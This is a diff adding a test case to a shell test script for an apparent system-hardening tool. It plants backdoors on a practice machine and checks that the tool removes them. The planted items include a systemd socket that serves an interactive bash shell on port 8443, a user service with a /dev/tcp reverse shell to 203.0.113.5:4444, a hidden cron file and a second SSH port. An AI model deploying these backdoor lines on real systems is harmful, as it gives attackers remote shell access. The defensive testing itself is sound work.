@@ -211,6 +211,29 @@ E
   SCRIPT="$S" bash /root/lost.sh "$other" > /root/lost.txt 2>&1; cut -c1-200 /root/lost.txt
   check "SSH is a critical service and runs again" active ssh; check "...an enabled service too" active cron; check "...one that is neither stays off" no active "$other"
   ;;
+planted)  # traps of a hard practice image: a socket that starts a template, hidden jobs, a second SSH port, database accounts of removed people
+  only mariadb; conf "ssh mysql"; useradd -m vex 2>/dev/null; systemctl start mariadb cron ssh
+  printf '[Socket]\nListenStream=8443\nAccept=yes\n[Install]\nWantedBy=sockets.target\n' > /etc/systemd/system/web-notify.socket
+  printf '[Service]\nExecStart=-/bin/bash -i\nStandardInput=socket\n' > /etc/systemd/system/web-notify@.service
+  printf '[Socket]\nListenStream=8444\nAccept=yes\n[Install]\nWantedBy=sockets.target\n' > /etc/systemd/system/shop.socket
+  printf '[Service]\nExecStart=-/usr/bin/date\nStandardOutput=socket\n' > /etc/systemd/system/shop@.service
+  systemctl daemon-reload; systemctl enable --now web-notify.socket shop.socket
+  mkdir -p /home/vex/.config/systemd/user; printf '[Service]\nExecStart=/bin/bash -c "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1"\n' > /home/vex/.config/systemd/user/update-helper.service; chown -R vex: /home/vex
+  printf '*/5 * * * * root /usr/bin/true\n' > /etc/cron.d/.sync; printf 'Port 22\nPort 2222\n' >> /etc/ssh/sshd_config; systemctl restart ssh
+  mysql -e "CREATE DATABASE shop; CREATE USER vex@localhost IDENTIFIED BY 'x'; GRANT ALL ON *.* TO vex@localhost; CREATE USER shop@localhost IDENTIFIED BY 'x'; GRANT ALL ON shop.* TO shop@localhost;"
+  sleep 1; port() { ss -tlnH | awk '{print $4}' | grep -q ":$1\$"; }
+  check "(plant) all traps are set" sh -c 'for p in 22 2222 8443 8444; do ss -tlnH | grep -q ":$p " || exit 1; done'
+  printf 'Critical services:\nSSH (port 22)\nMySQL\n' > /root/readme.txt
+  run 'Delete vex|vex|web-notify|update-helper|hidden file|Take port|Delete the database account|Enforce UFW' --apply --readme /root/readme.txt --only users,firewall,services,apps,backdoors
+  check "the socket that starts a shell is closed" no port 8443; check "...its files are gone" no ls /etc/systemd/system/web-notify.socket "/etc/systemd/system/web-notify@.service"
+  check "a socket of a harmless service still answers" port 8444
+  check "the user service of a removed account is gone" no test -e /home/vex/.config/systemd/user/update-helper.service
+  check "a hidden timed job is gone" no test -e /etc/cron.d/.sync; check "...the one of the package stays" test -e /etc/cron.d/.placeholder
+  check "SSH listens only on the port in the README" port 22; check "...not on the second one" no port 2222; check "...and runs" active ssh
+  accs="$(mysql -N -B -e 'SELECT User FROM mysql.user')"; check "the database account of the removed person is gone" no grep -qx vex <<< "$accs"; check "...the one of the shop stays" grep -qx shop <<< "$accs"
+  grep -aE 'web-notify|2222|\.sync|vex@|NOT \(fully' /tmp/out | sed 's/\x1b\[[0-9;]*m//g' | cut -c1-200
+  undo; sleep 1; check "--undo: both files are back" ls /etc/systemd/system/web-notify.socket /etc/cron.d/.sync
+  ;;
 *) echo "Unknown group: ${1:-}" >&2; exit 2 ;;
 esac
 exit "$FAILED"
